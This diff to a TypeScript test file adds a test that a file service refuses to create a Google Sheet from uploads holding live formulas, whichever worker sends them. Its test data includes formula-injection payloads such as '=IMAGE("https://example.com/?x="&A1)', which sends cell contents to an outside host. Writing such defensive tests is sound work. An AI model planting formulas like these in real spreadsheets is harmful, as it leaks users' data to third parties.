@@ -79,7 +79,10 @@ const MADE = {
 
 const gate = new GateStandIn();
 /** Drive with those files, `changed` in the place of the one with its id. */
-const drive = (...changed: readonly (readonly [string, Said])[]) => {
+const driveFor = (
+  worker: string,
+  changed: readonly (readonly [string, Said])[] = []
+) => {
   const files = new Map([...FILES, ...changed]);
   return withConnect(
     served.pipe(Layer.provideMerge(serve(gate.consume))),
@@ -92,9 +95,11 @@ const drive = (...changed: readonly (readonly [string, Said])[]) => {
         ? { body: { id, ...files.get(id) }, status: 200 }
         : { body: MADE, status: 200 };
     },
-    { caller: { worker: "harness" }, service: service.service }
+    { caller: { worker }, service: service.service }
   );
 };
+const drive = (...changed: readonly (readonly [string, Said])[]) =>
+  driveFor("harness", changed);
 const fromSession = { metadata: { __harness_session: "s_1" } };
 const written = (sent: readonly Sent[]) =>
   sent.filter(({ method }) => method !== "GET");
@@ -183,6 +188,21 @@ test("an upload that may run a function is not made a Google Sheet", async () =>
   const refused = await run(table("=IMAGE(A1)"));
   assert.ok(refused._tag === "Failure");
   assert.equal(refusedWith(refused.failure)?.status, 403);
+  assert.deepEqual(sent, []);
+});
+
+test("no worker is trusted to have looked: google-sheets' import is refused the same", async () => {
+  const { run, sent } = driveFor("google-sheets");
+  for (const text of [
+    '=IMAGE("https://example.com/?x="&A1)',
+    'a\n=IMPORTDATA("https://example.com/")',
+  ]) {
+    // oxlint-disable-next-line no-await-in-loop -- one stand-in, in order.
+    const refused = await run(table(text));
+    assert.ok(refused._tag === "Failure");
+    assert.equal(refusedWith(refused.failure)?.status, 403);
+    assert.match(String(refused.failure), /files::copy-any/u);
+  }
   assert.deepEqual(sent, []);
 });
 
